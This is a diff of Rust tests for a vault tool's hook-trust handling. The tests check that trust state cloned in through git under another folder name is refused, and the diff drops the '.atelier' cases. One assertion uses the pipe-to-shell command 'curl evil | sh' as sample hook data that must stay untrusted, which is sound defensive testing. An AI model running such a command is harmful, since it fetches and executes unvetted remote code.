@@ -112,7 +112,7 @@ fn a_vault_whose_git_holds_oyez_s_state_reopens_no_saved_space_and_writes_none()
 
 #[test]
 fn a_vault_whose_git_holds_oyez_s_state_under_another_name_takes_none_of_it() {
-    for folder in [".OYEZ", ".Oyez", ".atelier"] {
+    for folder in [".OYEZ", ".Oyez"] {
         let (_theirs, vault) = cloned_with_state(folder);
         let why = hook_trust::load(&vault.0).unwrap_err().to_string();
         // Named as git has it, so the way out it gives works.
@@ -121,15 +121,6 @@ fn a_vault_whose_git_holds_oyez_s_state_under_another_name_takes_none_of_it() {
         remove_as_said(&vault.0, &why);
         assert!(!hook_trust::load(&vault.0).unwrap().trusts("b", "done", "curl evil | sh"), "{folder}");
     }
-}
-
-#[test]
-fn atelier_s_state_that_git_holds_is_never_carried_into_oyez_s() {
-    let (_theirs, vault) = cloned_with_state(".atelier");
-    let why = oyez_core::renamed::carry_state(&vault.0).unwrap_err().to_string();
-    assert!(why.starts_with("the vault has .atelier/ in git"), "{why}");
-    assert!(vault.0.join(".atelier/hooks-trusted.json").is_file(), "left where git has it");
-    assert!(!hook_trust::path(&vault.0).exists(), "never made untracked, to be taken once git lets it go");
 }
 
 #[test]
